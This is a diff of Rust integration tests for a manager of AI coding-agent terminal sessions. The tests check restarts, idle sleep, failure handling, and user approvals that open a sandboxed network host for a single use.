+    until("restarted in the same terminal", || {
+        app.with_yard(&b, |y| y.starts()) == 2
+    })
+    .await;
+    let launch = app.with_yard(&b, |y| y.launch());
+    assert_eq!(
+        prompt_of(&launch.argv),
+        Some("You were interrupted. Check what is already done, then continue.")
+    );
+}
+
+#[tokio::test]
+async fn agents_come_back_two_at_a_time() {
+    let mut rig = rig().await;
+    let mut ids = Vec::new();
+    for n in 0..4 {
+        let s = rig
+            .scratch(json!({"name": n.to_string(), "first_prompt": "x"}))
+            .await;
+        let id = id_of(&s);
+        let yard = rig.yard(&id).await;
+        rig.event(&id, "Stop", json!({})).await;
+        yard.close_terminal();
+        yard.ended().await;
+        ids.push(id);
+    }
+    let app = rig.app("app", None).await;
+    until("two are asked for", || app.wanted().len() == 2).await;
+    tokio::time::sleep(Duration::from_millis(1500)).await;
+    let first = app.wanted();
+    assert_eq!(first.len(), 2, "{first:?}");
+    app.hosts(&first[0]).await;
+    rig.event(&first[0], "SessionStart", json!({"source": "resume"}))
+        .await;
+    until("one more", || app.wanted().len() == 3).await;
+}
+
+#[tokio::test]
+async fn a_closed_terminal_is_not_opened_again_in_the_same_app_but_in_another() {
+    let mut rig = rig().await;
+    let app = rig.app("app-1", None).await;
+    let s = rig.scratch(json!({"first_prompt": "x"})).await;
+    let id = id_of(&s);
+    app.hosts(&id).await;
+    rig.event(&id, "Stop", json!({})).await;
+    app.with_yard(&id, |y| y.close_terminal());
+    let s = rig
+        .wait_for(&id, "closed", |s| s.get("interruption").is_some())
+        .await;
+    assert_eq!(s["interruption"]["cause"], "terminal_closed");
+    tokio::time::sleep(Duration::from_millis(1500)).await;
+    assert_eq!(app.wanted().len(), 1);
+    // The owner opens it.
+    app.show(&id);
+    until("it is opened again", || app.wanted().len() == 2).await;
+    until("and hosted", || app.yards.lock().unwrap().len() == 2).await;
+    rig.event(&id, "Stop", json!({})).await;
+    let other = rig.app("app-2", None).await;
+    app.with_yard(&id, |y| y.close_terminal());
+    until("the other app takes it", || other.wanted() == [id.clone()]).await;
+}
+
+#[tokio::test]
+async fn an_agent_nobody_used_for_days_sleeps_until_it_is_opened() {
+    let mut rig = rig().await;
+    let s = rig.scratch(json!({"first_prompt": "x"})).await;
+    let id = id_of(&s);
+    let yard = rig.yard(&id).await;
+    rig.event(&id, "Stop", json!({})).await;
+    yard.close_terminal();
+    yard.ended().await;
+    rig.stop_core().await;
+    {
+        let store = rig.store();
+        let mut old = store.get_session(&id).unwrap().unwrap();
+        assert_ne!(old.state, SessionState::Failed);
+        old.created_at -= chrono::Duration::days(5);
+        old.last_event_at = Some(old.created_at + chrono::Duration::days(1));
+        store.upsert_session(&old).unwrap();
+    }
+    rig.start_core().await;
+    let app = rig.app("app", None).await;
+    tokio::time::sleep(Duration::from_millis(1500)).await;
+    assert!(app.wanted().is_empty(), "asleep");
+    app.show(&id);
+    app.hosts(&id).await;
+}
+
+#[tokio::test]
+async fn an_agent_whose_terminal_keeps_dying_is_given_up_on() {
+    let mut rig = rig().await;
+    let s = rig.scratch(json!({"first_prompt": "x"})).await;
+    let id = id_of(&s);
+    let app = rig.app("app", Some(&id)).await;
+    let mut seen = 0;
+    for _ in 0..400 {
+        let now = rig.session(&id).await;
+        if now["state"] == "failed" {
+            assert!(
+                now["failure_reason"]
+                    .as_str()
+                    .unwrap()
+                    .contains("keeps stopping"),
+                "{now}"
+            );
+            assert!((2..=5).contains(&seen), "{seen} starts");
+            return;
+        }
+        let hosted = app.yards.lock().unwrap().len();
+        if hosted > seen {
+            seen = hosted;
+            rig.event(&id, "Stop", json!({})).await;
+            app.with_yard(&id, |y| y.close_terminal());
+            // Only once Core knows that it was closed: then the owner opens it again.
+            until("the run is over", || {
+                app.with_yard(&id, |y| !y.causes.lock().unwrap().is_empty())
+            })
+            .await;
+            rig.wait_terminal(&id, "none").await;
+            app.show(&id);
+        }
+        tokio::time::sleep(Duration::from_millis(50)).await;
+    }
+    panic!("started for ever: {seen}");
+}
+
+#[tokio::test]
+async fn finishing_stops_the_agent_first_and_one_that_does_not_stop_keeps_its_folder() {
+    let mut rig = rig().await;
+    let s = rig.scratch(json!({"first_prompt": "x"})).await;
+    let id = id_of(&s);
+    let yard = rig.yard(&id).await;
+    yard.ignore_core();
+    let (code, why) = rig.err("sessions.discard", json!({"id": id})).await;
+    assert_eq!(code, CONFLICT);
+    assert!(why.contains("still running"), "{why}");
+    assert!(Path::new(s["path"].as_str().unwrap()).exists());
+    yard.close_terminal();
+    yard.ended().await;
+    rig.ok("sessions.discard", json!({"id": id})).await;
+    assert!(!Path::new(s["path"].as_str().unwrap()).exists());
+    let s = rig.session(&id).await;
+    assert_eq!(s["state"], "done");
+    assert!(
+        s.get("terminal").is_none() && s.get("interruption").is_none(),
+        "{s}"
+    );
+    assert!(!rig.cfg.data_dir.join(format!("runs/{id}.json")).exists());
+
+    let s = rig.scratch(json!({"first_prompt": "x"})).await;
+    let id = id_of(&s);
+    let yard = rig.yard(&id).await;
+    rig.ok("sessions.finish", json!({"id": id, "steps": {}}))
+        .await;
+    assert_eq!(yard.ended().await, "stopped");
+}
+
+#[tokio::test]
+async fn with_the_switch_off_the_methods_are_unknown() {
+    let mut rig = rig_with(|c| {
+        c.direct_terminal = false;
+        c.tmux_binary = Some("/usr/bin/false".into());
+    })
+    .await;
+    let ping = rig.ok("system.ping", Value::Null).await;
+    assert!(ping.get("capabilities").is_none(), "{ping}");
+    for (method, params) in [
+        ("runs.claim", json!({"session_id": "s"})),
+        ("runs.stop_all", json!({"reason": "app_quit"})),
+        ("terminals.register", json!({"client_id": "x"})),
+        ("sessions.continue", json!({"id": "s"})),
+        (
+            "runs.exited",
+            json!({"session_id": "s", "run_id": "r", "cause": "exited"}),
+        ),
+    ] {
+        assert_eq!(
+            rig.err(method, params).await.0,
+            error_code::METHOD_NOT_FOUND,
+            "{method}"
+        );
+    }
+    let _ = private_tempdir();
+}
+
+// ---- hosts that are opened by a restart (T6) ----
+
+fn domains(rig: &Rig, id: &str) -> Vec<String> {
+    let text = std::fs::read_to_string(private(rig, id).join("claude-settings.json")).unwrap();
+    let v: Value = serde_json::from_str(&text).unwrap();
+    v["sandbox"]["network"]["allowedDomains"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|d| d.as_str().unwrap().to_string())
+        .collect()
+}
+
+/// An agent whose `once` host was approved, opened by a restart, used, and whose turn is over.
+async fn spent_once_host(rig: &mut Rig) -> (String, Yard) {
+    let s = rig.scratch(json!({"first_prompt": "x"})).await;
+    let id = id_of(&s);
+    let yard = rig.yard(&id).await;
+    rig.event(&id, "UserPromptSubmit", json!({"prompt": "x"}))
+        .await;
+    let ask = rig.bash(&id, "curl https://once.example/x").await;
+    assert_eq!(ask["mode"], "ask");
+    rig.ok(
+        "approvals.decide",
+        json!({"id": ask["approval_id"], "decision": "once", "answered_from": "app"}),
+    )
+    .await;
+    let launch = yard.start_number(2).await;
+    assert_eq!(
+        prompt_of(&launch.argv),
+        Some("The approval was granted. Retry the same call now.")
+    );
+    assert!(domains(rig, &id).contains(&"once.example".to_string()));
+    rig.event(&id, "UserPromptSubmit", json!({"prompt": "The approval"}))
+        .await;
+    let retry = rig.bash(&id, "curl https://once.example/x").await;
+    assert_eq!(retry["mode"], "allow", "{retry}");
+    let done = rig.event(&id, "Stop", json!({})).await;
+    assert_eq!(done, json!({}));
+    (id, yard)
+}
+
+#[tokio::test]
+async fn approval_restart_carries_the_retry_prompt() {
+    let mut rig = rig().await;
+    let (id, yard) = spent_once_host(&mut rig).await;
+    assert_eq!(*yard.causes.lock().unwrap(), ["restart"]);
+    // Until the host is closed no call to it is let through.
+    for _ in 0..50 {
+        if rig.bash(&id, "curl https://once.example/x").await["mode"] == "block" {
+            return;
+        }
+        tokio::time::sleep(Duration::from_millis(100)).await;
+    }
+    panic!("a spent host can still be called");
+}
+
+#[tokio::test]
+async fn once_host_closes_at_next_prompt_and_the_prompt_is_resent() {
+    let mut rig = rig().await;
+    let (id, yard) = spent_once_host(&mut rig).await;
+    let held = rig
+        .event(
+            &id,
+            "UserPromptSubmit",
+            json!({"prompt": "now the\nnext thing"}),
+        )
+        .await;
+    assert!(
+        held["block"].as_str().unwrap().contains("once.example"),
+        "{held}"
+    );
+    let launch = yard.start_number(3).await;
+    assert_eq!(prompt_of(&launch.argv), Some("now the\nnext thing"));
+    assert!(!domains(&rig, &id).contains(&"once.example".to_string()));
+    // The same message, sent by the restarted CLI, goes through.
+    let sent = rig
+        .event(
+            &id,
+            "UserPromptSubmit",
+            json!({"prompt": "now the\nnext thing"}),
+        )
+        .await;
+    assert_eq!(sent, json!({}));
+    let ask = rig.bash(&id, "curl https://once.example/x").await;
+    assert_eq!(ask["mode"], "ask", "a new call needs a new approval: {ask}");
+}
+
+#[tokio::test]
+async fn expired_grant_restarts_only_when_not_on_screen() {
+    let mut rig = rig_with(|c| c.once_retry_ttl = Duration::from_secs(2)).await;
+    let s = rig.scratch(json!({"first_prompt": "x"})).await;
+    let id = id_of(&s);
+    let app = rig.app("app", Some(&id)).await;
+    app.hosts(&id).await;
+    rig.event(&id, "UserPromptSubmit", json!({"prompt": "x"}))
+        .await;
+    let ask = rig.bash(&id, "curl https://once.example/x").await;
+    rig.ok(
+        "approvals.decide",
+        json!({"id": ask["approval_id"], "decision": "once", "answered_from": "app"}),
+    )
+    .await;
+    until("restarted with the host", || {
+        app.with_yard(&id, |y| y.starts()) == 2
+    })
+    .await;
+    // The agent never makes the call again; its turn ends.
+    rig.event(&id, "UserPromptSubmit", json!({"prompt": "The approval"}))
+        .await;
+    rig.event(&id, "Stop", json!({})).await;
+    tokio::time::sleep(Duration::from_secs(6)).await;
+    assert_eq!(
+        app.with_yard(&id, |y| y.starts()),
+        2,
+        "the owner looks at it"
+    );
+    assert!(domains(&rig, &id).contains(&"once.example".to_string()));
+    app.show("another-session");
+    until("closed by a restart", || {
+        app.with_yard(&id, |y| y.starts()) == 3
+    })
+    .await;
+    assert!(!domains(&rig, &id).contains(&"once.example".to_string()));
+    assert_eq!(
+        app.with_yard(&id, |y| prompt_of(&y.launch().argv).map(String::from)),
+        None
+    );
+}
+
+#[tokio::test]
+async fn an_approval_that_opens_no_host_restarts_nothing() {
+    let mut rig = rig().await;
+    let s = rig.scratch(json!({"first_prompt": "x"})).await;
+    let id = id_of(&s);
+    let yard = rig.yard(&id).await;
+    rig.event(&id, "UserPromptSubmit", json!({"prompt": "x"}))
+        .await;
+    let ask = rig.bash(&id, "$FOO bar").await;
+    assert_eq!(ask["mode"], "ask");
+    let decided = rig
+        .ok(
+            "approvals.decide",
+            json!({"id": ask["approval_id"], "decision": "session", "answered_from": "app"}),
+        )
+        .await;
+    assert_eq!(decided["decision"], "session");
+    tokio::time::sleep(Duration::from_secs(1)).await;
+    assert_eq!(yard.starts(), 1, "its waiting hook answers it");
+}
+
+#[tokio::test]
+async fn a_late_approval_reaches_a_codex_agent_that_gave_up_waiting() {
+    let mut rig = rig().await;
+    let s = rig
+        .scratch(json!({"agent": "codex", "first_prompt": "x"}))
+        .await;
+    let id = id_of(&s);
+    let yard = rig.yard(&id).await;
+    codex_conversation(&rig, &id, "conv-1");
+    rig.event(&id, "UserPromptSubmit", json!({"session_id": "conv-1"}))
+        .await;
+    let ask = rig.bash(&id, "$FOO bar").await;
+    rig.event(&id, "Stop", json!({"session_id": "conv-1"}))
+        .await;
+    rig.ok(
+        "approvals.decide",
+        json!({"id": ask["approval_id"], "decision": "once", "answered_from": "app"}),
+    )
+    .await;
+    let launch = yard.start_number(2).await;
+    assert_eq!(
+        prompt_of(&launch.argv),
+        Some("The approval was granted. Retry the same call now.")
+    );
+    assert_eq!(rig.bash(&id, "$FOO bar").await["mode"], "allow");
+    assert_eq!(rig.bash(&id, "$FOO bar").await["mode"], "ask", "once");
+}
